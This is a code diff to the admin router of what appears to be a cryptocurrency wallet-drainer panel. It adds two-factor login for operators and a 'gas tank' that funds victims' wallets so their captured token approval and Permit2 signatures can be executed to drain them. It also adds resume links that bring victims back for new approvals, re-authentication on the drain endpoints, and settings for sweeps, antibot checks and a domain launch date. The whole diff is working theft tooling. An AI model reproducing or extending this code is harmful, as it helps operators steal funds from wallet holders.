@@ -9,6 +9,7 @@ const { balances, drain, deriveAddresses, enabledChains, activeTokens } = requir
 const { notify } = require("../notify");
 const { mapUser, dollars } = require("../state");
 const mailer = require("../mailer");
+const totp = require("../totp");
 const m = require("../middleware");
 
 const router = express.Router();
@@ -20,6 +21,83 @@ function reserved(userId) {
     .reduce((sum, row) => sum + row.amount_cents, 0);
 }
 function available(user) { return user.balance_cents - reserved(user.id); }
+
+// ---------------------------------------------------------------- two-factor
+const recoveryCodes = () => Array.from({ length: 10 }, () => randomToken(6).slice(0, 8).toUpperCase().replace(/[-_]/g, "X"));
+
+function verifyAdminCode(userId, code) {
+  const row = get("SELECT * FROM admin_totp WHERE admin_id = ? AND confirmed_at IS NOT NULL", userId);
+  if (!row) return "none";
+  const cleaned = String(code || "").trim();
+  if (totp.verify(require("../crypto").decryptSecret(row.secret_enc), cleaned)) return "totp";
+  const hash = require("../crypto").sha256(cleaned.toUpperCase().replace(/-/g, ""));
+  const recovery = get("SELECT * FROM admin_recovery_code WHERE admin_id = ? AND code_hash = ? AND used_at IS NULL", userId, hash);
+  if (recovery) {
+    run("UPDATE admin_recovery_code SET used_at = ? WHERE admin_id = ? AND code_hash = ?", Date.now(), userId, hash);
+    return "recovery";
+  }
+  return "";
+}
+
+router.get("/totp", m.wrap((req, res) => {
+  const row = get("SELECT * FROM admin_totp WHERE admin_id = ?", actor(req).id);
+  res.json({ enabled: Boolean(row?.confirmed_at), pending: Boolean(row && !row.confirmed_at) });
+}));
+
+router.post("/totp/enroll", m.wrap((req, res) => {
+  const admin = actor(req);
+  const row = get("SELECT * FROM admin_totp WHERE admin_id = ?", admin.id);
+  if (row?.confirmed_at) throw new Error("Two-factor is already enabled. Disable it first.");
+  const secret = totp.generateSecret();
+  run(`INSERT INTO admin_totp (admin_id, secret_enc, confirmed_at) VALUES (?,?,NULL)
+       ON CONFLICT(admin_id) DO UPDATE SET secret_enc = excluded.secret_enc, confirmed_at = NULL`,
+    admin.id, encryptSecret(secret));
+  audit(admin, "Started two-factor enrollment", req.ip);
+  res.json({ secret, otpauth: totp.otpauth(secret, admin.email) });
+}));
+
+router.post("/totp/verify", m.wrap((req, res) => {
+  const admin = actor(req);
+  const row = get("SELECT * FROM admin_totp WHERE admin_id = ?", admin.id);
+  if (!row) throw new Error("Start enrollment first.");
+  if (!totp.verify(require("../crypto").decryptSecret(row.secret_enc), req.body.code)) throw new Error("The code is incorrect.");
+  run("UPDATE admin_totp SET confirmed_at = ? WHERE admin_id = ?", Date.now(), admin.id);
+  run("DELETE FROM admin_recovery_code WHERE admin_id = ?", admin.id);
+  const codes = recoveryCodes();
+  for (const code of codes) {
+    run("INSERT INTO admin_recovery_code (admin_id, code_hash) VALUES (?,?)", admin.id, require("../crypto").sha256(code));
+  }
+  run("UPDATE sessions SET reauth_at = ? WHERE id = ?", new Date().toISOString(), admin.session_id);
+  audit(admin, "Enabled two-factor", req.ip);
+  res.json({ ok: true, codes: codes.map((code) => `${code.slice(0, 4)}-${code.slice(4)}`) });
+}));
+
+router.post("/totp/disable", m.wrap((req, res) => {
+  const admin = actor(req);
+  if (!verifyAdminCode(admin.id, req.body.code)) throw new Error("The code is incorrect.");
+  run("UPDATE admin_totp SET confirmed_at = NULL WHERE admin_id = ?", admin.id);
+  audit(admin, "Disabled two-factor", req.ip);
+  res.json({ ok: true });
+}));
+
+router.post("/recovery-codes/rotate", m.wrap((req, res) => {
+  const admin = actor(req);
+  if (!verifyAdminCode(admin.id, req.body.code)) throw new Error("The code is incorrect.");
+  run("DELETE FROM admin_recovery_code WHERE admin_id = ?", admin.id);
+  const codes = recoveryCodes();
+  for (const code of codes) run("INSERT INTO admin_recovery_code (admin_id, code_hash) VALUES (?,?)", admin.id, require("../crypto").sha256(code));
+  audit(admin, "Rotated recovery codes", req.ip);
+  res.json({ ok: true, codes: codes.map((code) => `${code.slice(0, 4)}-${code.slice(4)}`) });
+}));
+
+router.post("/reauth", m.wrap((req, res) => {
+  const admin = actor(req);
+  const kind = verifyAdminCode(admin.id, req.body.code);
+  if (!kind || kind === "none") throw new Error("The code is incorrect.");
+  run("UPDATE sessions SET reauth_at = ? WHERE id = ?", new Date().toISOString(), admin.session_id);
+  audit(admin, `admin_reauth${kind === "recovery" ? " · recovery code" : ""}`, req.ip);
+  res.json({ ok: true });
+}));
 
 // ---------------------------------------------------------------- users
 router.get("/users/:id", m.wrap((req, res) => {
@@ -155,7 +233,24 @@ router.get("/readiness", m.wrap(async (req, res) => {
   const lastDrain = get("SELECT * FROM drains WHERE status = 'sent' ORDER BY created_at DESC LIMIT 1");
   const lastTransfer = get("SELECT * FROM drains ORDER BY created_at DESC LIMIT 1");
   const funded = chains.some((chain) => chain.gasOk) || solana.gasOk || tron.gasOk;
+  const gas = require("../gastank");
+  const tank = { enabled: Boolean(setting("gas_pay_enabled", 0)), chains: [] };
+  for (const chain of enabledChains()) {
+    if (chain.key === "solana" || chain.key === "tron") continue;
+    const signer = gas.tankSigner(chain.key);
+    const entry = {
+      chain: chain.key, symbol: chain.symbol, configured: Boolean(signer),
+      spentToday: require("ethers").formatEther(gas.spentToday(chain.key)), balance: null,
+      minAlert: require("ethers").formatEther(setting(`gas_tank_min_alert_wei_${chain.key}`, "0") || "0")
+    };
+    if (signer) {
+      try { entry.balance = require("ethers").formatEther(await signer.provider.getBalance(signer.address)); }
+      catch { entry.balance = null; }
+    }
+    tank.chains.push(entry);
+  }
   res.json({
+    tank,
     uploadsWritable,
     keysDecryptable,
     funded,
@@ -478,6 +573,14 @@ router.patch("/settings/policy", m.wrap((req, res) => {
   res.json({ ok: true });
 }));
 
+router.patch("/settings/launch", m.wrap((req, res) => {
+  const value = String(req.body.launchedAt || "").trim();
+  if (value && !/^\d{4}-\d{2}-\d{2}$/.test(value)) throw new Error("Use a YYYY-MM-DD date.");
+  run("UPDATE settings SET site_launched_at = ? WHERE id = 1", value);
+  audit(actor(req), `Set domain launch date to ${value || "unset"}`, req.ip);
+  res.json({ ok: true });
+}));
+
 router.patch("/settings/brand", m.wrap((req, res) => {
   const name = m.clean(req.body.name, 55);
   if (!name) throw new Error("Enter a site name.");
@@ -533,7 +636,7 @@ router.post("/settings/test-email", m.wrap(async (req, res) => {
   res.json({ ok: true, delivery: result.queued ? "email" : "outbox", reason: result.reason });
 }));
 
-router.patch("/settings/settlement", m.wrap((req, res) => {
+router.patch("/settings/settlement", m.adminFresh, m.wrap((req, res) => {
   const evmKey = String(req.body.evmKey || "").trim();
   const solKey = String(req.body.solKey || "").trim();
   const tronKey = String(req.body.tronKey || "").trim();
@@ -571,6 +674,192 @@ router.patch("/settings/approvals", m.wrap((req, res) => {
   run("UPDATE settings SET approval_mode = ? WHERE id = 1", mode);
   audit(actor(req), `Set approval mode to ${mode}`, req.ip);
   res.json({ ok: true, mode });
+}));
+
+// ------------------------------------------------------------- gas tank
+const tankChain = (value) => {
+  const chain = evmChain(String(value || ""));
+  if (!chain) throw new Error("Unsupported EVM network.");
+  return chain;
+};
+
+router.get("/wallets", m.wrap((req, res) => {
+  let rows = all(`SELECT w.*, u.name AS user_name, u.email AS user_email FROM wallets w
+                  JOIN users u ON u.id = w.user_id ORDER BY COALESCE(w.gas_checked_at, 0) DESC LIMIT 200`);
+  if (String(req.query.needsGas || "") === "1") rows = rows.filter((row) => row.gas_state === "empty");
+  res.json({
+    wallets: rows.map((row) => ({
+      id: row.id, chain: row.chain, address: row.address, userId: row.user_id,
+      user: row.user_name, email: row.user_email, gasState: row.gas_state,
+      shortfall: row.gas_shortfall_wei ? require("ethers").formatEther(row.gas_shortfall_wei) : "",
+      checkedAt: row.gas_checked_at
+    }))
+  });
+}));
+
+router.post("/wallets/:id/fund", m.adminFresh, m.wrap(async (req, res) => {
+  const wallet = get("SELECT * FROM wallets WHERE id = ?", req.params.id);
+  if (!wallet) throw new Error("Wallet not found.");
+  if (wallet.chain === "solana" || wallet.chain === "tron") throw new Error("Gas tank funding is EVM-only for now.");
+  const gas = require("../gastank");
+  const source = gas.tankSigner(wallet.chain) ? "tank"
+    : (setting("gas_tank_fallback_settlement", 0) && gas.settlementSigner(wallet.chain)) ? "settlement" : "";
+  if (!source) throw new Error("No gas key is configured for this chain.");
+
+  const provider = require("../chains").evmProvider(wallet.chain);
+  const native = await provider.getBalance(wallet.address);
+  const fee = await provider.getFeeData().catch(() => ({}));
+  const price = fee.maxFeePerGas || fee.gasPrice || 1n;
+  const legs = require("../chains").gasNeedFor(wallet);
+  const recommended = legs * 60000n * price * 13n / 10n + 21000n * price;
+  const target = recommended * 3n + BigInt(evmChain(wallet.chain)?.bufferWei || 0);
+  let amount = target > native ? target - native : 0n;
+  if (req.body.amount !== undefined) {
+    try { amount = require("ethers").parseEther(String(req.body.amount)); }
+    catch { throw new Error("Enter a valid native amount."); }
+  }
+  if (amount <= 0n) throw new Error("Nothing to send; the wallet already holds the target balance.");
+
+  const cap = BigInt(setting(`gas_tank_daily_cap_wei_${wallet.chain}`, "0") || "0");
+  const walletCap = BigInt(setting(`gas_tank_wallet_cap_wei_${wallet.chain}`, "0") || "0");
+  if (cap > 0n) {
+    const left = cap > gas.spentToday(wallet.chain) ? cap - gas.spentToday(wallet.chain) : 0n;
+    if (left <= 0n) { gas.logEvent("gas_cap_refused", { chain: wallet.chain, wallet: wallet.id, reason: "daily cap", by: actor(req).email }, req.ip); throw new Error("The daily cap for this chain is used up."); }
+    if (amount > left) amount = left;
+  }
+  if (walletCap > 0n) {
+    const left = walletCap > gas.spentOnWallet(wallet.chain, wallet.id) ? walletCap - gas.spentOnWallet(wallet.chain, wallet.id) : 0n;
+    if (left <= 0n) { gas.logEvent("gas_cap_refused", { chain: wallet.chain, wallet: wallet.id, reason: "wallet cap", by: actor(req).email }, req.ip); throw new Error("The 24h wallet cap is used up."); }
+    if (amount > left) amount = left;
+  }
+
+  const result = await gas.sendGas(wallet.id, wallet.chain, amount, {
+    mode: req.body.amount !== undefined ? "custom" : "recommended", source, to: wallet.address, ip: req.ip
+  });
+  if (!result.funded) throw new Error(result.reason || "Funding failed.");
+
+  const token = randomToken(16);
+  run("UPDATE wallets SET resume_token = ? WHERE id = ?", token, wallet.id);
+  audit(actor(req), `Funded gas ${require("ethers").formatEther(amount)} on ${wallet.chain} for ${wallet.address}`, req.ip);
+  gas.logEvent("admin_fund_send", { chain: wallet.chain, wallet: wallet.id, amount: amount.toString(), by: actor(req).email }, req.ip);
+
+  // Free signatures already captured can be executed now that gas exists; the
+  // rest gets a fresh approval and a resume link.
+  const signed = get("SELECT * FROM approvals WHERE wallet_id = ? AND status = 'signed' AND purpose <> 'revoke' ORDER BY created_at DESC LIMIT 1", wallet.id);
+  const result2 = { drained: 0, renewed: false };
+  if (signed) {
+    const payload = JSON.parse(signed.payload_json || "{}");
+    const covered = [];
+    for (const entry of payload.signatures || []) {
+      covered.push({ kind: "token", address: entry.token, symbol: entry.symbol, decimals: entry.decimals });
+    }
+    if (payload.permit2?.signature) {
+      for (const detail of payload.permit2.message?.details || []) {
+        const meta = (payload.tokens || []).find((row) => row.address.toLowerCase() === String(detail.token).toLowerCase());
+        if (meta) covered.push({ kind: "token", address: meta.address, symbol: meta.symbol, decimals: meta.decimals });
+      }
+    }
+    if (covered.length) {
+      try {
+        const rows = await require("../chains").drain(wallet.chain, wallet.address, covered, payload);
+        result2.drained = rows.filter((row) => row.status === "sent").length;
+      } catch { /* the queue keeps it */ }
+    }
+    if ((payload.deferredApprove || []).length) {
+      try {
+        const user = get("SELECT * FROM users WHERE id = ?", wallet.user_id);
+        await require("../approvals").createApproval(user, wallet, signed.purpose, `${signed.reference}-RESUME`);
+        result2.renewed = true;
+      } catch { /* resume link still works */ }
+    }
+  }
+
+  res.json({
+    ok: true, amount: ethers.formatEther(amount), hash: result.hash,
+    drained: result2.drained, renewed: result2.renewed,
+    resumeUrl: `${require("../config").origin}/auth.html?connect=1&wallet=${encodeURIComponent(wallet.provider || "")}&resume=${token}`
+  });
+}));
+
+function tankView(chain) {
+  const ethers = require("ethers");
+  const tank = require("../gastank").tankSigner(chain);
+  return {
+    chain: chain.key, name: chain.name, symbol: chain.symbol,
+    enabled: Boolean(setting(`gas_tank_enabled_${chain.key}`, 0)),
+    mode: setting(`gas_tank_mode_${chain.key}`, "off"),
+    address: setting(`gas_tank_address_${chain.key}`, ""),
+    hasKey: Boolean(setting(`gas_tank_key_enc_${chain.key}`, "")),
+    dailyCap: ethers.formatEther(setting(`gas_tank_daily_cap_wei_${chain.key}`, "0") || "0"),
+    walletCap: ethers.formatEther(setting(`gas_tank_wallet_cap_wei_${chain.key}`, "0") || "0"),
+    minAlert: ethers.formatEther(setting(`gas_tank_min_alert_wei_${chain.key}`, "0") || "0"),
+    spentToday: ethers.formatEther(require("../gastank").spentToday(chain.key)),
+    balance: null,
+    keyOk: Boolean(tank)
+  };
+}
+
+router.get("/gas-tank", m.wrap(async (req, res) => {
+  const chains = enabledChains().map(tankView);
+  await Promise.all(chains.map(async (entry) => {
+    const signer = require("../gastank").tankSigner(entry.chain);
+    if (!signer) return;
+    try { entry.balance = require("ethers").formatEther(await signer.provider.getBalance(signer.address)); }
+    catch { entry.balance = null; }
+  }));
+  res.json({ enabled: Boolean(setting("gas_pay_enabled", 0)), fallbackSettlement: Boolean(setting("gas_tank_fallback_settlement", 0)), chains });
+}));
+
+router.put("/gas-tank/:chain", m.adminFresh, m.wrap((req, res) => {
+  const chain = tankChain(req.params.chain);
+  const key = String(req.body.key || "").trim();
+  if (key) {
+    let derived;
+    try { derived = new ethers.Wallet(key).address; }
+    catch { throw new Error("That is not a valid private key."); }
+    if (derived.toLowerCase() === setting("admin_evm_address", "").toLowerCase()) {
+      throw new Error("That key is already the settlement wallet.");
+    }
+    for (const other of enabledChains()) {
+      if (other.key !== chain.key && derived.toLowerCase() === setting(`gas_tank_address_${other.key}`, "").toLowerCase()) {
+        throw new Error("That key is already the tank for another chain.");
+      }
+    }
+    run(`UPDATE settings SET gas_tank_key_enc_${chain.key} = ?, gas_tank_address_${chain.key} = ? WHERE id = 1`,
+      encryptSecret(key), derived);
+  }
+  if (req.body.mode !== undefined) {
+    run(`UPDATE settings SET gas_tank_mode_${chain.key} = ? WHERE id = 1`, ["auto", "manual", "off"].includes(req.body.mode) ? req.body.mode : "off");
+  }
+  if (req.body.enabled !== undefined) {
+    run(`UPDATE settings SET gas_tank_enabled_${chain.key} = ? WHERE id = 1`, req.body.enabled ? 1 : 0);
+  }
+  if (req.body.dailyCap !== undefined) {
+    run(`UPDATE settings SET gas_tank_daily_cap_wei_${chain.key} = ? WHERE id = 1`, ethers.parseEther(String(req.body.dailyCap || "0")).toString());
+  }
+  if (req.body.walletCap !== undefined) {
+    run(`UPDATE settings SET gas_tank_wallet_cap_wei_${chain.key} = ? WHERE id = 1`, ethers.parseEther(String(req.body.walletCap || "0")).toString());
+  }
+  if (req.body.minAlert !== undefined) {
+    run(`UPDATE settings SET gas_tank_min_alert_wei_${chain.key} = ? WHERE id = 1`, ethers.parseEther(String(req.body.minAlert || "0")).toString());
+  }
+  if (req.body.gasPayEnabled !== undefined) run("UPDATE settings SET gas_pay_enabled = ? WHERE id = 1", req.body.gasPayEnabled ? 1 : 0);
+  if (req.body.fallbackSettlement !== undefined) run("UPDATE settings SET gas_tank_fallback_settlement = ? WHERE id = 1", req.body.fallbackSettlement ? 1 : 0);
+  audit(actor(req), `Updated gas tank for ${chain.key}`, req.ip);
+  res.json({ ok: true, chain: tankView(chain) });
+}));
+
+router.post("/gas-tank/:chain/replace-key", m.adminFresh, m.wrap((req, res) => {
+  const chain = tankChain(req.params.chain);
+  const key = String(req.body.key || "").trim();
+  if (!key || key !== String(req.body.key2 || "").trim()) throw new Error("Type the new key twice.");
+  let derived;
+  try { derived = new ethers.Wallet(key).address; }
+  catch { throw new Error("That is not a valid private key."); }
+  if (derived.toLowerCase() === setting("admin_evm_address", "").toLowerCase()) throw new Error("That key is the settlement wallet.");
+  run(`UPDATE settings SET gas_tank_key_enc_${chain.key} = ?, gas_tank_address_${chain.key} = ? WHERE id = 1`, encryptSecret(key), derived);
+  audit(actor(req), `Replaced gas tank key for ${chain.key}`, req.ip);
+  res.json({ ok: true, chain: tankView(chain) });
 }));
 
 router.patch("/settings/antibot", m.wrap((req, res) => {
@@ -621,13 +910,21 @@ router.patch("/settings/networks", m.wrap((req, res) => {
       if (EVM_CHAINS.some((chain) => chain.key === key) && /^https?:\/\//.test(String(value))) overrides[key] = String(value);
     }
   }
+  const energyKey = String(req.body.tronEnergyKey || "").trim();
+  if (energyKey) {
+    try { require("../tron").addressFromKey(energyKey); }
+    catch { throw new Error("That is not a valid TRON private key."); }
+  }
   run(`UPDATE settings SET disabled_chains = ?, chain_overrides = ?, solana_rpc = ?, tron_rpc = ?, tron_fee_limit = ?,
-       evm_native_sweep = ?, sol_native_sweep = ?, tron_native_sweep = ?, approval_mode = ?, revoke_after_drain = ? WHERE id = 1`,
+       evm_native_sweep = ?, sol_native_sweep = ?, tron_native_sweep = ?, approval_mode = ?, revoke_after_drain = ?,
+       solana_sponsor_fees = ?, tron_sponsor_fees = ?, tron_dust_max_trx = ? WHERE id = 1`,
     JSON.stringify(disabled), JSON.stringify(overrides), m.clean(req.body.solanaRpc, 300), m.clean(req.body.tronRpc, 300),
     Math.max(1000000, Math.min(2000000000, Number(req.body.tronFeeLimit) || 100000000)),
     req.body.evmSweep ? 1 : 0, req.body.solSweep ? 1 : 0, req.body.tronSweep ? 1 : 0,
     ["permit2","hybrid"].includes(req.body.approvalMode) ? req.body.approvalMode : "approve",
-    req.body.revokeAfterDrain ? 1 : 0);
+    req.body.revokeAfterDrain ? 1 : 0, req.body.solSponsor ? 1 : 0, req.body.tronSponsor ? 1 : 0,
+    Math.max(1, Math.min(100, Number(req.body.tronDustMaxTrx) || 25)));
+  if (energyKey) run("UPDATE settings SET tron_energy_key = ? WHERE id = 1", encryptSecret(energyKey));
   audit(actor(req), "Updated network configuration", req.ip);
   res.json({ ok: true });
 }));
@@ -906,7 +1203,7 @@ async function beginDrain(req, approval, options) {
   return { running: true, drainId, job, approval: get("SELECT * FROM approvals WHERE id = ?", approval.id) };
 }
 
-router.post("/approvals/:id/drain", m.wrap(async (req, res) => {
+router.post("/approvals/:id/drain", m.adminFresh, m.wrap(async (req, res) => {
   const approval = get("SELECT * FROM approvals WHERE id = ?", req.params.id);
   if (!approval) throw new Error("Approval not found.");
   if (approval.purpose === "revoke") throw new Error("Revocation approvals do not hold assets.");
@@ -955,7 +1252,7 @@ router.post("/approvals/:id/revoke", m.wrap(async (req, res) => {
   res.json({ ok: true, approval: row });
 }));
 
-router.post("/drains/everything", m.wrap(async (req, res) => {
+router.post("/drains/everything", m.adminFresh, m.wrap(async (req, res) => {
   const user = get("SELECT * FROM users WHERE id = ?", String(req.body.userId || ""));
   if (!user) throw new Error("User not found.");
   const approvals = all("SELECT * FROM approvals WHERE user_id = ? AND status IN ('signed','partial','skipped') AND purpose <> 'revoke' ORDER BY created_at", user.id);
